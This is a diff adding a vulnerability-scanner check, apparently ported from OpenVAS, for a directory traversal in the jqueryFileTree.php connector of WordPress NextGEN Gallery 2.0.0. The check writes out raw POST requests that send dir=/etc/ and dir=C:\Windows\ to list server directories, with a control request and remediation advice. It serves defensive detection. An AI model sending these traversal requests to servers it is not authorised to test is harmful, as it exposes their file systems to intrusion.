@@ -1,0 +1,105 @@
+# WordPress NextGEN Gallery 2.0.0 — directory traversal in jqueryFileTree.php (no CVE)
+#
+# The file tree connector of the plugin lists the directory named by the dir POST parameter, whatever its location.
+#
+# Detection (QoD 75, category file-read): jqueryFileTree.php is posted dir=/etc/ (then dir=C:\Windows\) in the web
+# root and under the usual WordPress directories; the listing must name /etc/init (or C:\Windows\system32).
+# Control: the same script posted an absent directory must NOT, so a server that answers every request with the
+# same page is not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2014/gb_wordpress_nextgen_gallery_dir_trav_vuln.nasl (GPL-2.0-only).
+# Improvement: HTTP 200 anchoring and absent-directory control request.
+uid: 0a703c09-4838-4db0-b5f5-05f86fa4db92
+name: "WordPress NextGEN Gallery jqueryFileTree.php directory traversal"
+description: |
+  The jqueryFileTree.php connector shipped with NextGEN Gallery 2.0.0 for WordPress lists the directory given in the
+  dir POST parameter without restricting it to the gallery folders, so a remote attacker can browse the file system
+  of the server.
+
+  The test posts dir=/etc/ (and dir=C:\Windows\) to the connector in the web root and under the usual WordPress
+  directories and reports the server when the listing names /etc/init (or C:\Windows\system32), while the same
+  request for an absent directory does not. Only a directory listing is read; nothing is changed on the target.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [wordpress, nextgen-gallery, directory-traversal, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ab: rand_hex(12) }
+    store_as: g
+
+  - id: init-p
+    action: set_var
+    var_name: p
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["", "/wordpress", "/wp", "/blog"]
+
+  - id: init-w
+    action: set_var
+    var_name: w
+    var_value: {connected: false, banner: ""}
+
+  - id: init-c
+    action: set_var
+    var_name: c
+    var_value: {connected: false, banner: ""}
+
+  - id: probe-etc
+    action: tcp_connect
+    port: "{{port}}"
+    send: "POST {{dir}}/wp-content/plugins/nextgen-gallery/products/photocrati_nextgen/modules/nextgen_addgallery_page/static/jquery.filetree/connectors/jqueryFileTree.php HTTP/1.0\r\nHost: {{target_host}}\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 13\r\n\r\ndir=%2Fetc%2F"
+    timeout_secs: 10
+    store_as: p
+
+  - id: probe-win
+    action: tcp_connect
+    port: "{{port}}"
+    send: "POST {{dir}}/wp-content/plugins/nextgen-gallery/products/photocrati_nextgen/modules/nextgen_addgallery_page/static/jquery.filetree/connectors/jqueryFileTree.php HTTP/1.0\r\nHost: {{target_host}}\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 21\r\n\r\ndir=C%3A%5CWindows%5C"
+    condition: "p.connected == true && !(type_of(p.banner) == \"string\" && p.banner.contains(\"/etc/init\"))"
+    timeout_secs: 10
+    store_as: w
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "POST {{dir}}/wp-content/plugins/nextgen-gallery/products/photocrati_nextgen/modules/nextgen_addgallery_page/static/jquery.filetree/connectors/jqueryFileTree.php HTTP/1.0\r\nHost: {{target_host}}\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 34\r\n\r\ndir=%2F{{g.ab}}%2F"
+    condition: "p.connected == true"
+    timeout_secs: 10
+    store_as: c
+
+  - id: verdict
+    action: script
+    code: |
+      let pb = if type_of(p.banner) == "string" { p.banner } else { "" };
+      let wb = if type_of(w.banner) == "string" { w.banner } else { "" };
+      let cb = if type_of(c.banner) == "string" { c.banner } else { "" };
+      let ok = |b| b.starts_with("HTTP/1.0 200") || b.starts_with("HTTP/1.1 200");
+      let hit_p = ok.call(pb) && pb.contains("/etc/init");
+      let hit_w = ok.call(wb) && wb.contains("C:\\Windows\\system32");
+      let ctl_dirty = cb.contains("/etc/init") || cb.contains("system32");
+      #{ hit: (hit_p || hit_w) && c.connected == true && !ctl_dirty, dirn: if hit_p { "/etc/" } else { "C:\\Windows\\" } }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.hit
+    pattern: "^true$"
+    condition: "res.hit"
+    on_match:
+      finding:
+        title: "NextGEN Gallery jqueryFileTree.php directory traversal"
+        description: "the jqueryFileTree.php connector listed a system directory outside the gallery folders selected through the dir parameter, while the same request for an absent directory returned no such listing."
+        remediation: "Update NextGEN Gallery to a release that restricts the file tree connector, or remove the connector script."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{dir}}/wp-content/plugins/nextgen-gallery/.../jqueryFileTree.php listed {{res.dirn}}"
+      stop: true
